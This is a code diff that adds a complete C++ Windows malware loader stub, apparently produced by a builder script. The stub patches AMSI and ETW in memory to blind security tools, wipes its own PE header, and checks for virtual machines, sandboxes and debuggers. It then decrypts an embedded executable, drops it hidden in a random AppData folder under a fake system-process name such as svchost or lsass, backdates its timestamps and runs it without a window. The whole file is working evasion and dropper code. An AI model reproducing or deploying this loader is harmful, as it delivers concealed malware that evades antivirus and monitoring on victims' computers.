@@ -1,0 +1,782 @@
+#include <windows.h>
+#include <string>
+#include <vector>
+#include <fstream>
+#include <random>
+#include <shlobj.h>
+#include <tlhelp32.h>
+#include <iostream>
+#include <chrono>
+#include <iomanip>
+
+#define DECRYPTION_KEY "DECRYPTION_KEY_PLACEHOLDER"
+
+//#define _DEBUG
+
+#define DEBUG_LOGGING
+
+// EMBEDDED_EXE_DATA_PLACEHOLDER
+
+// PROTECTION_TOGGLES_START
+// ANTI_DEBUG_TOGGLE
+// ANTI_VM_TOGGLE
+// ANTI_SANDBOX_TOGGLE
+// BYPASS_AMSI_TOGGLE
+// PATCH_ETW_TOGGLE
+// PROTECTION_TOGGLES_END
+
+// Debug logging function
+void DebugLog(const std::string& message) {
+#ifdef DEBUG_LOGGING
+    std::string logPath = "./exe_loader_debug.log";
+    std::ofstream logFile(logPath, std::ios::app);
+    if (logFile.is_open()) {
+        auto now = std::chrono::system_clock::now();
+        auto now_time = std::chrono::system_clock::to_time_t(now);
+        logFile << "[" << std::put_time(std::localtime(&now_time), "%Y-%m-%d %H:%M:%S") << "] " << message << std::endl;
+        logFile.close();
+    }
+    std::cout << "[DEBUG] " << message << std::endl;
+#endif
+}
+
+// String encryption/decryption using DECRYPTION_KEY
+std::string DecryptString(const std::string& encrypted) {
+    std::string key = DECRYPTION_KEY;
+    std::string decrypted;
+    for (size_t i = 0; i < encrypted.size(); i++) {
+        decrypted += (char)(encrypted[i] ^ key[i % key.length()]);
+    }
+    return decrypted;
+}
+
+// Encrypted strings (encrypted at build time by stub-builder.php)
+namespace EncryptedStrings {
+    // Registry strings
+    const std::string REGISTRY_KEY_PATH = "ENCRYPTED_REGISTRY_KEY_PATH";
+    const std::string REGISTRY_VALUE_AUTHENTICATION = "ENCRYPTED_REGISTRY_VALUE_AUTHENTICATION";
+    const std::string REGISTRY_VALUE_BUILD_ID = "ENCRYPTED_REGISTRY_VALUE_BUILD_ID";
+    
+    // DLL and function names
+    const std::string NTDLL_DLL = "ENCRYPTED_NTDLL_DLL";
+    const std::string AMSI_DLL = "ENCRYPTED_AMSI_DLL";
+    const std::string ETW_EVENT_WRITE = "ENCRYPTED_ETW_EVENT_WRITE";
+    const std::string AMSI_SCAN_BUFFER = "ENCRYPTED_AMSI_SCAN_BUFFER";
+    
+    // Authentication and Build ID
+    const std::string AUTHENTICATION = "ENCRYPTED_AUTHENTICATION";
+    const std::string BUILD_ID = "ENCRYPTED_BUILD_ID";
+}
+
+std::string XorStr(const std::vector<uint8_t>& bytes, uint8_t key) {
+    std::string s;
+    for (auto b : bytes) s += (char)(b ^ key);
+    return s;
+}
+
+void PatchMem(void* address, const std::vector<uint8_t>& bytes) {
+    DWORD oldProtect;
+    VirtualProtect(address, bytes.size(), PAGE_EXECUTE_READWRITE, &oldProtect);
+    memcpy(address, bytes.data(), bytes.size());
+    VirtualProtect(address, bytes.size(), oldProtect, &oldProtect);
+}
+
+void BypassAMSI() {
+    if (!enable_bypass_amsi) return;
+    std::string sAmsi = DecryptString(EncryptedStrings::AMSI_DLL);
+    HMODULE hAmsi = LoadLibraryA(sAmsi.c_str());
+    if (hAmsi) {
+        std::string sFunc = DecryptString(EncryptedStrings::AMSI_SCAN_BUFFER);
+        void* pAmsiScanBuffer = (void*)GetProcAddress(hAmsi, sFunc.c_str());
+        if (pAmsiScanBuffer) {
+            // mov eax, 0x80070057; ret
+            std::vector<uint8_t> patch = { 0xB8, 0x57, 0x00, 0x07, 0x80, 0xC3 }; 
+            PatchMem(pAmsiScanBuffer, patch);
+        }
+    }
+}
+
+void PatchETW() {
+    if (!enable_patch_etw) return;
+    std::string sNtdll = DecryptString(EncryptedStrings::NTDLL_DLL);
+    HMODULE hNtdll = LoadLibraryA(sNtdll.c_str());
+    if (hNtdll) {
+        std::string sFunc = DecryptString(EncryptedStrings::ETW_EVENT_WRITE);
+        void* pEtwEventWrite = (void*)GetProcAddress(hNtdll, sFunc.c_str());
+        if (pEtwEventWrite) {
+            // xor eax, eax; ret
+            std::vector<uint8_t> patch = { 0x33, 0xC0, 0xC3 };
+            PatchMem(pEtwEventWrite, patch);
+        }
+    }
+}
+
+void wipe_pe_header() {
+    LPVOID base = (LPVOID)GetModuleHandleA(nullptr);
+    DWORD old = 0;
+    VirtualProtect(base, 0x1000, PAGE_READWRITE, &old);
+    memset(base, 0, 0x1000);
+    VirtualProtect(base, 0x1000, old, &old);
+}
+
+bool IsVMOrSandbox() {
+    DebugLog("IsVMOrSandbox: Starting checks");
+    if (enable_anti_vm) {
+        DebugLog("IsVMOrSandbox: Anti-VM enabled");
+        SYSTEM_INFO si;
+        GetSystemInfo(&si);
+        DebugLog("IsVMOrSandbox: CPU cores: " + std::to_string(si.dwNumberOfProcessors));
+        if (si.dwNumberOfProcessors < 2) {
+            DebugLog("IsVMOrSandbox: CPU cores < 2, returning true (VM detected)");
+            return true;
+        }
+
+        MEMORYSTATUSEX ms;
+        ms.dwLength = sizeof(ms);
+        GlobalMemoryStatusEx(&ms);
+        DebugLog("IsVMOrSandbox: Total RAM: " + std::to_string(ms.ullTotalPhys / (1024 * 1024 * 1024)) + " GB");
+        if (ms.ullTotalPhys < (4ULL * 1024 * 1024 * 1024)) {
+            DebugLog("IsVMOrSandbox: RAM < 4GB, returning true (VM detected)");
+            return true;
+        }
+
+        ULARGE_INTEGER freeBytes, totalBytes, totalFree;
+        if (GetDiskFreeSpaceExA("C:\\", &freeBytes, &totalBytes, &totalFree)) {
+             DebugLog("IsVMOrSandbox: Disk size: " + std::to_string(totalBytes.QuadPart / (1024 * 1024 * 1024)) + " GB");
+             if (totalBytes.QuadPart < (60ULL * 1024 * 1024 * 1024)) {
+                 DebugLog("IsVMOrSandbox: Disk < 60GB, returning true (VM detected)");
+                 return true; // < 60GB
+             }
+        }
+    }
+    
+    if (enable_anti_sandbox) {
+        DebugLog("IsVMOrSandbox: Anti-sandbox enabled");
+         int width = GetSystemMetrics(SM_CXSCREEN);
+         int height = GetSystemMetrics(SM_CYSCREEN);
+         DebugLog("IsVMOrSandbox: Resolution: " + std::to_string(width) + "x" + std::to_string(height));
+         if (width < 1024 || height < 768) {
+             DebugLog("IsVMOrSandbox: Resolution too low, returning true (sandbox detected)");
+             return true;
+         }
+    }
+    DebugLog("IsVMOrSandbox: No VM/sandbox detected, returning false");
+    return false;
+}
+
+bool IsDebuggerPresentCheck() {
+    if (!enable_anti_debug) return false;
+    return IsDebuggerPresent();
+}
+
+static bool check_ram() {
+    MEMORYSTATUSEX ms{};
+    ms.dwLength = sizeof(ms);
+    GlobalMemoryStatusEx(&ms);
+    bool result = ms.ullTotalPhys >= 2ULL * 1024 * 1024 * 1024;
+    DebugLog("check_ram: Total RAM: " + std::to_string(ms.ullTotalPhys / (1024 * 1024 * 1024)) + " GB, result: " + std::string(result ? "PASS" : "FAIL"));
+    return result;
+}
+
+static bool check_screen() {
+    int width = GetSystemMetrics(SM_CXSCREEN);
+    int height = GetSystemMetrics(SM_CYSCREEN);
+    bool result = width > 800 || height > 600;
+    DebugLog("check_screen: Resolution: " + std::to_string(width) + "x" + std::to_string(height) + ", result: " + std::string(result ? "PASS" : "FAIL"));
+    return result;
+}
+
+static bool check_process_count() {
+    HANDLE snap = CreateToolhelp32Snapshot(TH32CS_SNAPPROCESS, 0);
+    if (snap == INVALID_HANDLE_VALUE) {
+        DebugLog("check_process_count: Snapshot failed, returning true (FAIL)");
+        return true;
+    }
+    PROCESSENTRY32W pe{};
+    pe.dwSize = sizeof(pe);
+    int n = 0;
+    if (Process32FirstW(snap, &pe))
+        do { n++; } while (Process32NextW(snap, &pe));
+    CloseHandle(snap);
+    bool result = n >= 30;
+    DebugLog("check_process_count: Process count: " + std::to_string(n) + ", result: " + std::string(result ? "PASS" : "FAIL"));
+    return result;
+}
+
+bool is_safe_environment() {
+    DebugLog("is_safe_environment: Starting checks");
+    bool ram_ok = check_ram();
+    bool screen_ok = check_screen();
+    bool process_ok = check_process_count();
+    bool result = ram_ok && screen_ok && process_ok;
+    DebugLog("is_safe_environment: Final result: " + std::string(result ? "PASS" : "FAIL"));
+    return result;
+}
+
+std::vector<uint8_t> DecryptExeData(const std::vector<uint8_t>& encryptedData, const std::string& key) {
+    std::vector<uint8_t> decryptedData(encryptedData.size());
+    for (size_t i = 0; i < encryptedData.size(); i++) {
+        decryptedData[i] = encryptedData[i] ^ key[i % key.length()];
+    }
+    return decryptedData;
+}
+
+const std::vector<std::wstring> LegitimateNames = {
+    L"svchost.exe",
+    L"RuntimeBroker.exe",
+    L"dllhost.exe",
+    L"conhost.exe",
+    L"SearchProtocolHost.exe",
+    L"SearchFilterHost.exe",
+    L"WmiPrvSE.exe",
+    L"backgroundTaskHost.exe",
+    L"taskhostw.exe",
+    L"dwm.exe",
+    L"fontdrvhost.exe",
+    L"csrss.exe",
+    L"LogonUI.exe",
+    L"winlogon.exe",
+    L"services.exe",
+    L"lsass.exe",
+    L"smss.exe",
+    L"audiodg.exe",
+    L"spoolsv.exe",
+    L"SgrmBroker.exe",
+    L"SecurityHealthService.exe",
+    L"MemCompression.exe",
+    L"MsMpEng.exe",
+    L"dasHost.exe",
+    L"SystemSettingsBroker.exe",
+    L"sihost.exe",
+    L"ctfmon.exe",
+    L"explorer.exe",
+    L"ShellExperienceHost.exe",
+    L"StartMenuExperienceHost.exe",
+    L"TextInputHost.exe",
+    L"ApplicationFrameHost.exe",
+    L"SearchApp.exe",
+    L"SearchIndexer.exe",
+    L"WidgetService.exe",
+    L"MoUsoCoreWorker.exe",
+    L"TrustedInstaller.exe",
+    L"TiWorker.exe",
+    L"wuauclt.exe",
+    L"msiexec.exe",
+    L"taskeng.exe",
+    L"taskhost.exe",
+    L"unsecapp.exe",
+    L"WUDFHost.exe",
+    L"CompPkgSrv.exe",
+    L"CompatTelRunner.exe",
+    L"DeviceCensus.exe",
+    L"smartscreen.exe",
+    L"NisSrv.exe",
+    L"MpCmdRun.exe",
+    L"SppExtComObj.exe",
+    L"slui.exe",
+    L"consent.exe",
+    L"LockApp.exe",
+    L"UserOOBEBroker.exe",
+    L"PickerHost.exe",
+    L"PhoneExperienceHost.exe",
+    L"YourPhone.exe",
+    L"Video.UI.exe",
+    L"Calculator.exe",
+    L"Narrator.exe",
+    L"osk.exe",
+    L"Magnify.exe",
+    L"SnippingTool.exe",
+    L"GameBar.exe",
+    L"GameBarPresenceWriter.exe"
+};
+
+std::wstring GenerateRandomFilename() {
+    std::random_device rd;
+    std::mt19937 gen(rd());
+    std::uniform_int_distribution<> NameDis(0, LegitimateNames.size() - 1);
+    std::uniform_int_distribution<> PatternDis(0, 6);
+    
+    std::wstring BaseName = LegitimateNames[NameDis(gen)];
+    
+    size_t dotPos = BaseName.find(L".exe");
+    if (dotPos != std::wstring::npos) {
+        BaseName = BaseName.substr(0, dotPos);
+    }
+    
+    // Choose a legitimate-looking naming pattern
+    int pattern = PatternDis(gen);
+    switch (pattern) {
+        case 0:
+            // Use as-is (e.g., "svchost.exe")
+            return BaseName + L".exe";
+        case 1:
+            // Add 32-bit suffix (e.g., "RuntimeBroker32.exe")
+            return BaseName + L"32.exe";
+        case 2:
+            // Add 64-bit suffix (e.g., "RuntimeBroker64.exe")
+            return BaseName + L"64.exe";
+        case 3:
+            // Add x86 suffix (e.g., "svchost_x86.exe")
+            return BaseName + L"_x86.exe";
+        case 4:
+            // Add x64 suffix (e.g., "svchost_x64.exe")
+            return BaseName + L"_x64.exe";
+        case 5:
+            // Add version suffix (e.g., "RuntimeBroker_v1.exe")
+            return BaseName + L"_v1.exe";
+        case 6:
+            // Add version suffix (e.g., "RuntimeBroker_v2.exe")
+            return BaseName + L"_v2.exe";
+        default:
+            return BaseName + L".exe";
+    }
+}
+
+bool WriteAuthToRegistry(const std::string& auth) {
+    DebugLog("WriteAuthToRegistry: Starting");
+    std::string keyPath = DecryptString(EncryptedStrings::REGISTRY_KEY_PATH);
+    std::string valueName = DecryptString(EncryptedStrings::REGISTRY_VALUE_AUTHENTICATION);
+    DebugLog("WriteAuthToRegistry: Decrypted registry paths");
+    
+    int size_needed = MultiByteToWideChar(CP_UTF8, 0, keyPath.c_str(), -1, NULL, 0);
+    std::vector<wchar_t> wideKeyPath(size_needed);
+    MultiByteToWideChar(CP_UTF8, 0, keyPath.c_str(), -1, wideKeyPath.data(), size_needed);
+    
+    int value_size_needed = MultiByteToWideChar(CP_UTF8, 0, valueName.c_str(), -1, NULL, 0);
+    std::vector<wchar_t> wideValueName(value_size_needed);
+    MultiByteToWideChar(CP_UTF8, 0, valueName.c_str(), -1, wideValueName.data(), value_size_needed);
+    
+    HKEY hKey;
+    LONG result = RegCreateKeyExW(
+        HKEY_CURRENT_USER,
+        wideKeyPath.data(),
+        0,
+        NULL,
+        REG_OPTION_NON_VOLATILE,
+        KEY_WRITE,
+        NULL,
+        &hKey,
+        NULL
+    );
+    
+    if (result != ERROR_SUCCESS) {
+        DebugLog("WriteAuthToRegistry: RegCreateKeyExW failed with error: " + std::to_string(result));
+        return false;
+    }
+    DebugLog("WriteAuthToRegistry: Registry key created/opened successfully");
+    
+    int auth_size_needed = MultiByteToWideChar(CP_UTF8, 0, auth.c_str(), -1, NULL, 0);
+    std::vector<wchar_t> wideAuth(auth_size_needed);
+    MultiByteToWideChar(CP_UTF8, 0, auth.c_str(), -1, wideAuth.data(), auth_size_needed);
+    
+    result = RegSetValueExW(
+        hKey,
+        wideValueName.data(),
+        0,
+        REG_SZ,
+        (const BYTE*)wideAuth.data(),
+        (wideAuth.size() - 1) * sizeof(wchar_t)
+    );
+    
+    RegCloseKey(hKey);
+    DebugLog("WriteAuthToRegistry: RegSetValueExW result: " + std::to_string(result));
+    return (result == ERROR_SUCCESS);
+}
+
+bool WriteBuildIDToRegistry(const std::string& BuildID) {
+    std::string keyPath = DecryptString(EncryptedStrings::REGISTRY_KEY_PATH);
+    std::string valueName = DecryptString(EncryptedStrings::REGISTRY_VALUE_BUILD_ID);
+    
+    int size_needed = MultiByteToWideChar(CP_UTF8, 0, keyPath.c_str(), -1, NULL, 0);
+    std::vector<wchar_t> wideKeyPath(size_needed);
+    MultiByteToWideChar(CP_UTF8, 0, keyPath.c_str(), -1, wideKeyPath.data(), size_needed);
+    
+    int value_size_needed = MultiByteToWideChar(CP_UTF8, 0, valueName.c_str(), -1, NULL, 0);
+    std::vector<wchar_t> wideValueName(value_size_needed);
+    MultiByteToWideChar(CP_UTF8, 0, valueName.c_str(), -1, wideValueName.data(), value_size_needed);
+    
+    HKEY hKey;
+    LONG result = RegCreateKeyExW(
+        HKEY_CURRENT_USER,
+        wideKeyPath.data(),
+        0,
+        NULL,
+        REG_OPTION_NON_VOLATILE,
+        KEY_WRITE,
+        NULL,
+        &hKey,
+        NULL
+    );
+    
+    if (result != ERROR_SUCCESS) {
+        return false;
+    }
+    
+    int build_size_needed = MultiByteToWideChar(CP_UTF8, 0, BuildID.c_str(), -1, NULL, 0);
+    std::vector<wchar_t> wideBuildID(build_size_needed);
+    MultiByteToWideChar(CP_UTF8, 0, BuildID.c_str(), -1, wideBuildID.data(), build_size_needed);
+    
+    result = RegSetValueExW(
+        hKey,
+        wideValueName.data(),
+        0,
+        REG_SZ,
+        (const BYTE*)wideBuildID.data(),
+        (wideBuildID.size() - 1) * sizeof(wchar_t)
+    );
+    
+    RegCloseKey(hKey);
+    return (result == ERROR_SUCCESS);
+}
+
+bool ExtractAndExecuteExe(const std::string& auth, const std::string& BuildID) {
+    DebugLog("ExtractAndExecuteExe: Starting");
+    DebugLog("ExtractAndExecuteExe: Auth length: " + std::to_string(auth.length()));
+    DebugLog("ExtractAndExecuteExe: BuildID: " + BuildID);
+    
+    if (!WriteAuthToRegistry(auth)) {
+        DebugLog("ExtractAndExecuteExe: WriteAuthToRegistry failed");
+        return false;
+    }
+    DebugLog("ExtractAndExecuteExe: WriteAuthToRegistry succeeded");
+
+    WriteBuildIDToRegistry(BuildID);
+    DebugLog("ExtractAndExecuteExe: WriteBuildIDToRegistry completed");
+    
+    // Decrypt the embedded exe data
+    std::string decryptionKey = DECRYPTION_KEY;
+    std::vector<uint8_t> decryptedData = DecryptExeData(embedded_exe_data, decryptionKey);
+    DebugLog("ExtractAndExecuteExe: Decrypted data size: " + std::to_string(decryptedData.size()));
+    
+    wchar_t localAppDataPath[MAX_PATH];
+    HRESULT result = SHGetFolderPathW(NULL, CSIDL_LOCAL_APPDATA, NULL, 0, localAppDataPath);
+    if (result != S_OK) {
+        DebugLog("ExtractAndExecuteExe: SHGetFolderPathW failed with HRESULT: " + std::to_string(result));
+        
+        // Fallback to environment variable
+        DWORD size = GetEnvironmentVariableW(L"LOCALAPPDATA", localAppDataPath, MAX_PATH);
+        if (size == 0 || size > MAX_PATH) {
+            DebugLog("ExtractAndExecuteExe: GetEnvironmentVariableW for LOCALAPPDATA failed, error: " + std::to_string(GetLastError()));
+            return false;
+        }
+        DebugLog("ExtractAndExecuteExe: Using LOCALAPPDATA environment variable as fallback");
+    }
+    DebugLog("ExtractAndExecuteExe: Got LocalAppData path");
+
+    const std::vector<std::wstring> TargetDirectories = {
+        L"Microsoft\\Windows\\Caches",
+        L"Microsoft\\Windows\\Explorer",
+        L"Microsoft\\Windows\\Templates",
+        L"Microsoft\\Windows\\Themes",
+        L"Microsoft\\Windows\\WER",
+        L"Microsoft\\Windows\\History",
+        L"Microsoft\\Windows\\INetCache",
+        L"Microsoft\\Windows\\WebCache",
+        L"Microsoft\\Windows\\AppCache",
+        L"Microsoft\\Windows\\Notifications",
+        L"Microsoft\\Edge\\User Data",
+        L"Microsoft\\Edge\\User Data\\Default",
+        L"Microsoft\\OneDrive\\logs",
+        L"Microsoft\\OneDrive\\settings",
+        L"Microsoft\\Teams\\Cache",
+        L"Microsoft\\Windows Defender\\Scans",
+        L"Google\\Chrome\\User Data",
+        L"Google\\Chrome\\User Data\\Default",
+        L"Google\\Update",
+        L"Mozilla\\Firefox\\Profiles",
+        L"Opera Software\\Opera Stable",
+        L"BraveSoftware\\Brave-Browser\\User Data",
+        L"Discord\\Cache",
+        L"Discord\\Code Cache",
+        L"Spotify\\Data",
+        L"Spotify\\Storage",
+        L"Adobe\\Acrobat\\DC",
+        L"Adobe\\Common",
+        L"Skype\\DataRv",
+        L"Slack\\Cache",
+        L"Zoom\\logs",
+        L"Temp",
+        L"NVIDIA Corporation",
+        L"NVIDIA Corporation\\NvBackend",
+        L"AMD\\CN",
+        L"Intel\\ShaderCache",
+        L"D3DSCache",
+        L"Steam",
+        L"Steam\\logs",
+        L"EpicGamesLauncher\\Saved",
+        L"Battle.net\\Cache",
+        L"Riot Games\\Riot Client\\Logs",
+        L"Electronic Arts\\EA Desktop\\Cache",
+        L"Ubisoft Game Launcher\\logs"
+    };
+
+    std::random_device rd;
+    std::mt19937 gen(rd());
+    std::uniform_int_distribution<> dis(0, TargetDirectories.size() - 1);
+    
+    std::wstring randomSubDir = TargetDirectories[dis(gen)];
+    std::wstring finalDir = std::wstring(localAppDataPath) + L"\\" + randomSubDir;
+    DebugLog("ExtractAndExecuteExe: Selected directory: " + std::string(randomSubDir.begin(), randomSubDir.end()));
+
+    // SHCreateDirectoryExW creates the full path recursively if needed
+    int dirResult = SHCreateDirectoryExW(NULL, finalDir.c_str(), NULL);
+    DebugLog("ExtractAndExecuteExe: SHCreateDirectoryExW result: " + std::to_string(dirResult));
+    if (dirResult != ERROR_SUCCESS && dirResult != ERROR_FILE_EXISTS && dirResult != ERROR_ALREADY_EXISTS) {
+        DebugLog("ExtractAndExecuteExe: Directory creation failed, falling back to Temp");
+        // Fallback to Temp if creation fails
+        wchar_t tempPath[MAX_PATH];
+        GetTempPathW(MAX_PATH, tempPath);
+        finalDir = std::wstring(tempPath);
+        // Remove trailing backslash if present to match behavior
+        if (!finalDir.empty() && finalDir.back() == L'\\') {
+            finalDir.pop_back();
+        }
+    }
+    DebugLog("ExtractAndExecuteExe: Final directory set");
+    
+    std::wstring RandomFilename = GenerateRandomFilename();
+    std::wstring exePathStr = finalDir + L"\\" + RandomFilename;
+    DebugLog("ExtractAndExecuteExe: Generated filename: " + std::string(RandomFilename.begin(), RandomFilename.end()));
+    
+    int size_needed = WideCharToMultiByte(CP_UTF8, 0, exePathStr.c_str(), -1, NULL, 0, NULL, NULL);
+    std::vector<char> narrowPath(size_needed);
+    WideCharToMultiByte(CP_UTF8, 0, exePathStr.c_str(), -1, narrowPath.data(), size_needed, NULL, NULL);
+    std::string narrowPathStr(narrowPath.data());
+    DebugLog("ExtractAndExecuteExe: Full path: " + narrowPathStr);
+
+    std::ofstream file(narrowPathStr, std::ios::binary);
+    if (!file.is_open()) {
+        DebugLog("ExtractAndExecuteExe: Failed to open file for writing");
+        return false;
+    }
+    DebugLog("ExtractAndExecuteExe: File opened successfully");
+    
+    file.write(reinterpret_cast<const char*>(decryptedData.data()), decryptedData.size());
+    file.close();
+    DebugLog("ExtractAndExecuteExe: File written, size: " + std::to_string(decryptedData.size()) + " bytes");
+    
+    if (!file.good()) {
+        DebugLog("ExtractAndExecuteExe: File write verification failed");
+        return false;
+    }
+    DebugLog("ExtractAndExecuteExe: File write verified");
+    
+    SetFileAttributesW(exePathStr.c_str(), FILE_ATTRIBUTE_HIDDEN | FILE_ATTRIBUTE_SYSTEM | FILE_ATTRIBUTE_TEMPORARY);
+    DebugLog("ExtractAndExecuteExe: File attributes set");
+
+    HANDLE hFile = CreateFileW(exePathStr.c_str(), FILE_WRITE_ATTRIBUTES, 0, NULL, OPEN_EXISTING, 0, NULL);
+    if (hFile != INVALID_HANDLE_VALUE) {
+        FILETIME ft;
+        
+        std::random_device rd;
+        std::mt19937 gen(rd());
+        std::uniform_int_distribution<> yearDis(2018, 2020);
+        std::uniform_int_distribution<> monthDis(1, 12);
+        std::uniform_int_distribution<> dayDis(1, 28);
+        std::uniform_int_distribution<> hourDis(1, 24);
+        
+        SYSTEMTIME st = {
+            (WORD)yearDis(gen), 
+            (WORD)monthDis(gen), 
+            0, 
+            (WORD)dayDis(gen), 
+            (WORD)hourDis(gen),
+            0, 0, 0
+        };
+        SystemTimeToFileTime(&st, &ft);
+        SetFileTime(hFile, &ft, &ft, &ft);
+        CloseHandle(hFile);
+        DebugLog("ExtractAndExecuteExe: File timestamp set");
+    }
+    
+    STARTUPINFOW si = { sizeof(si) };
+    PROCESS_INFORMATION pi = { 0 };
+    
+    si.dwFlags = STARTF_USESHOWWINDOW;
+#ifdef _DEBUG
+    si.wShowWindow = SW_SHOWNORMAL;
+#else
+    si.wShowWindow = SW_HIDE;
+#endif
+    
+    DebugLog("ExtractAndExecuteExe: About to call CreateProcessW");
+    BOOL success = CreateProcessW(
+        exePathStr.c_str(),
+        NULL,
+        NULL,
+        NULL,
+        FALSE,
+#ifdef _DEBUG
+        0,
+#else
+        CREATE_NO_WINDOW,
+#endif
+        NULL,
+        NULL,
+        &si,
+        &pi
+    );
+    
+    if (!success) {
+        DWORD error = GetLastError();
+        DebugLog("ExtractAndExecuteExe: CreateProcessW failed with error: " + std::to_string(error));
+        DeleteFileW(exePathStr.c_str());
+        return false;
+    }
+    DebugLog("ExtractAndExecuteExe: CreateProcessW succeeded, PID: " + std::to_string(pi.dwProcessId));
+    
+    CloseHandle(pi.hThread);
+    CloseHandle(pi.hProcess);
+    DebugLog("ExtractAndExecuteExe: Process handles closed, returning true");
+    
+    return true;
+}
+
+void SetupConsoleMode() {
+    HANDLE hInput = GetStdHandle(STD_INPUT_HANDLE);
+    if (hInput != INVALID_HANDLE_VALUE) {
+        DWORD mode;
+        if (GetConsoleMode(hInput, &mode)) {
+            mode &= ~(ENABLE_MOUSE_INPUT | ENABLE_QUICK_EDIT_MODE);
+            mode |= (ENABLE_EXTENDED_FLAGS | ENABLE_PROCESSED_INPUT | ENABLE_ECHO_INPUT);
+            SetConsoleMode(hInput, mode);
+        }
+    }
+    
+    // Also configure output handle
+    HANDLE hOutput = GetStdHandle(STD_OUTPUT_HANDLE);
+    if (hOutput != INVALID_HANDLE_VALUE) {
+        DWORD mode;
+        if (GetConsoleMode(hOutput, &mode)) {
+            mode |= ENABLE_VIRTUAL_TERMINAL_PROCESSING;
+            SetConsoleMode(hOutput, mode);
+        }
+    }
+}
+
+
+bool IsParentProcessExplorer() {
+    DebugLog("IsParentProcessExplorer: Starting check");
+    HANDLE hSnapshot = CreateToolhelp32Snapshot(TH32CS_SNAPPROCESS, 0);
+    if (hSnapshot == INVALID_HANDLE_VALUE) {
+        DebugLog("IsParentProcessExplorer: First snapshot failed, returning false");
+        return false;
+    }
+    
+    PROCESSENTRY32W pe32;
+    pe32.dwSize = sizeof(PROCESSENTRY32W);
+    
+    DWORD currentPid = GetCurrentProcessId();
+    DWORD parentPid = 0;
+    DebugLog("IsParentProcessExplorer: Current PID: " + std::to_string(currentPid));
+    
+    if (Process32FirstW(hSnapshot, &pe32)) {
+        do {
+            if (pe32.th32ProcessID == currentPid) {
+                parentPid = pe32.th32ParentProcessID;
+                DebugLog("IsParentProcessExplorer: Found parent PID: " + std::to_string(parentPid));
+                break;
+            }
+        } while (Process32NextW(hSnapshot, &pe32));
+    }
+    
+    CloseHandle(hSnapshot);
+    
+    if (parentPid == 0) {
+        DebugLog("IsParentProcessExplorer: Parent PID is 0, returning false");
+        return false;
+    }
+    
+    // Check if parent is explorer.exe
+    hSnapshot = CreateToolhelp32Snapshot(TH32CS_SNAPPROCESS, 0);
+    if (hSnapshot == INVALID_HANDLE_VALUE) {
+        DebugLog("IsParentProcessExplorer: Second snapshot failed, returning false");
+        return false;
+    }
+    
+    bool isExplorer = false;
+    if (Process32FirstW(hSnapshot, &pe32)) {
+        do {
+            if (pe32.th32ProcessID == parentPid) {
+                std::wstring parentName = pe32.szExeFile;
+                isExplorer = (wcscmp(pe32.szExeFile, L"explorer.exe") == 0);
+                DebugLog("IsParentProcessExplorer: Parent process name: " + std::string(parentName.begin(), parentName.end()) + ", isExplorer: " + std::string(isExplorer ? "true" : "false"));
+                break;
+            }
+        } while (Process32NextW(hSnapshot, &pe32));
+    }
+    
+    CloseHandle(hSnapshot);
+    DebugLog("IsParentProcessExplorer: Final result: " + std::string(isExplorer ? "true" : "false"));
+    return isExplorer;
+}
+
+void SleepObfuscated(DWORD milliseconds) {
+    // Split sleep into smaller chunks to avoid detection
+    DWORD chunkSize = 100;
+    DWORD chunks = milliseconds / chunkSize;
+    DWORD remainder = milliseconds % chunkSize;
+    
+    for (DWORD i = 0; i < chunks; i++) {
+        Sleep(chunkSize);
+        // Add some junk operations
+        volatile int dummy = 0;
+        for (int j = 0; j < 100; j++) {
+            dummy += j;
+        }
+    }
+    
+    if (remainder > 0) {
+        Sleep(remainder);
+    }
+}
+
+#pragma comment(linker, "/SUBSYSTEM:WINDOWS /ENTRY:mainCRTStartup")
+
+int main(int argc, char* argv[]) {
+    DebugLog("main: Starting exe_loader");
+    SetupConsoleMode();
+    DebugLog("main: Console mode setup complete");
+
+    DebugLog("main: Calling PatchETW");
+    PatchETW();
+    DebugLog("main: PatchETW completed");
+    
+    DebugLog("main: Calling BypassAMSI");
+    BypassAMSI();
+    DebugLog("main: BypassAMSI completed");
+    
+    DebugLog("main: Calling wipe_pe_header");
+    wipe_pe_header();
+    DebugLog("main: wipe_pe_header completed");
+    
+    // Protection checks using new comprehensive environment check
+    DebugLog("main: Checking safe environment");
+    if (!is_safe_environment()) {
+        DebugLog("main: Environment check FAILED - exiting");
+        return 1;
+    }
+    DebugLog("main: Environment check passed");
+    
+    // Additional parent process check
+    DebugLog("main: Checking parent process");
+    if (!IsParentProcessExplorer()) {
+        DebugLog("main: Parent is not explorer - sleeping for 3 seconds");
+        SleepObfuscated(3000); // Delay if not launched by explorer
+    }
+    DebugLog("main: Parent process check completed");
+
+    DebugLog("main: Decrypting authentication and BuildID");
+    std::string auth = DecryptString(EncryptedStrings::AUTHENTICATION);
+    std::string BuildID = DecryptString(EncryptedStrings::BUILD_ID);
+    DebugLog("main: Auth decrypted, BuildID: " + BuildID);
+    
+    DebugLog("main: Sleeping for 1 second before extraction");
+    SleepObfuscated(1000); // Small delay before extraction
+    
+    DebugLog("main: Calling ExtractAndExecuteExe");
+    bool result = ExtractAndExecuteExe(auth, BuildID);
+    DebugLog("main: ExtractAndExecuteExe returned: " + std::string(result ? "true" : "false"));
+    
+    return result ? 0 : 1;
+}
